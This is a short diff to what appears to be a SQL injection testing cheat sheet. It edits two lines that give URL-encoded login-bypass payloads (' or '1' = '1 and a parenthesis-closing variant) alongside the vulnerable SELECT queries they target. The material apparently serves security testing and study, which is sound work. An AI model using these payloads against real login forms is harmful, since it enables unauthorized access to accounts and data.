@@ -7,7 +7,7 @@
 ```
 ## Select query testing 
 ```
-'%20or%20'1'%20=%20'1     --- ' or '1' = '1  - SELECT * FROM Users WHERE Username='$username' AND Password='$password'
-'%20or%20'1'%20=%20'1'))/*  --- ' or '1' = '1'))/* - SELECT * FROM Users WHERE ((Username='$username') AND (Password=MD5('$password'))) 
+'%20or%20'1'%20=%20'1     --' or '1' = '1  - e.g.:SELECT * FROM Users WHERE Username='$username' AND Password='$password'
+'%20or%20'1'%20=%20'1'))/*  -' or '1' = '1'))/* -e.g.: SELECT * FROM Users WHERE ((Username='$username')  
 ```
 
